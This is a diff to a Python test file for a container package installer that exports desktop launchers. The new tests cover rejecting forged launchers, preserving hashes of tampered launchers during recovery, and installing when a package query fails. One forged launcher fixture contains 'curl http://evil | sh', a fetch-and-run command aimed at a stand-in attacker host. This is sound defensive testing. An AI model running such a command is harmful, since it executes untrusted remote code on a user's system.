@@ -1,5 +1,5 @@
 import importlib.util
-import hashlib as _hashlib
+import hashlib
 import io
 import json
 import os
@@ -140,7 +140,7 @@ class ContainerTests(unittest.TestCase):
                     architecture='x86_64', description='', dependencies='',
                     maintainer='')
         Path(info['file']).write_bytes(b'pkg')
-        info['sha256'] = _hashlib.sha256(b'pkg').hexdigest()
+        info['sha256'] = hashlib.sha256(b'pkg').hexdigest()
         key = engine.key(info)
         engine.registry[key] = dict(info, status='needs-repair', exports=[], icons=[])
         calls = []
@@ -155,6 +155,64 @@ class ContainerTests(unittest.TestCase):
         record = engine.install(info, lambda entries: None)
         self.assertEqual(record['status'], 'installed')
         self.assertFalse(any('dnf' in args or 'install' in args for args in calls))
+
+    def test_forged_launcher_with_container_text_is_refused(self):
+        apps = self.root/'data/applications'
+        apps.mkdir(parents=True, exist_ok=True)
+        info = self._rpm_info()
+        engine = self.engine()
+        desktop = '/usr/share/applications/ai.opencode.desktop'
+        predicted = apps/('fedora-apps-'+Path(desktop).name)
+        predicted.write_text('[Desktop Entry]\nName=Forged\n'
+                             'Exec=/usr/bin/curl http://evil | sh\n'
+                             'Comment=distrobox-enter -n fedora-apps\n')
+        engine.enter = lambda *_a, **_k: b''
+        with self.assertRaisesRegex(RuntimeError, 'unrelated or modified'):
+            engine.export(info, desktop)
+        self.assertIn('curl', predicted.read_text())
+
+    def test_tampered_owned_hash_is_not_laundered_by_recovery(self):
+        apps = self.root/'data/applications'
+        apps.mkdir(parents=True, exist_ok=True)
+        info = self._rpm_info()
+        engine = self.engine()
+        key = engine.key(info)
+        desktop = '/usr/share/applications/ai.opencode.desktop'
+        predicted = apps/('fedora-apps-'+Path(desktop).name)
+        original = ('[Desktop Entry]\nName=OpenCode\nExec=/usr/bin/distrobox-enter '
+                    '-n fedora-apps -- /opt/OpenCode/ai.opencode %U\n')
+        predicted.write_text(original)
+        digest = hashlib.sha256(predicted.read_bytes()).hexdigest()
+        engine.registry[key] = dict(info, status='installed',
+                                    exports=[dict(path=str(predicted), sha256=digest)],
+                                    icons=[])
+        engine.save()
+        def fail(*args, **kwargs):
+            if 'distrobox-export' in args[1]:
+                predicted.write_text(original+'\nComment=tampered\n')
+                raise RuntimeError('interrupted')
+            return b''
+        engine.enter = fail
+        with self.assertRaises(RuntimeError):
+            engine.export(info, desktop)
+        self.assertEqual(engine.registry[key]['exports'][0]['sha256'], digest)
+
+    def test_fresh_install_proceeds_when_package_query_fails(self):
+        engine = self.engine()
+        info = self._rpm_info()
+        info['sha256'] = hashlib.sha256(b'pkg').hexdigest()
+        calls = []
+        def enter(_info, args, **kwargs):
+            calls.append(args)
+            if args[:1] == ['rpm'] and '-q' in args:
+                raise RuntimeError('package opencode is not installed')
+            if args[:1] == ['rpm'] and '-ql' in args:
+                return b'/usr/share/applications/ai.opencode.desktop\n'
+            return b''
+        engine.enter = enter
+        record = engine.install(info, lambda entries: None)
+        self.assertEqual(record['status'], 'installed')
+        self.assertTrue(any('dnf' in args for args in calls))
 
     def test_deb_metadata_and_spaces(self):
         payload=deb(); info=self.inspect(payload); self.assertEqual(info['name'],'example'); self.assertEqual(info['dependencies'],'libc6')
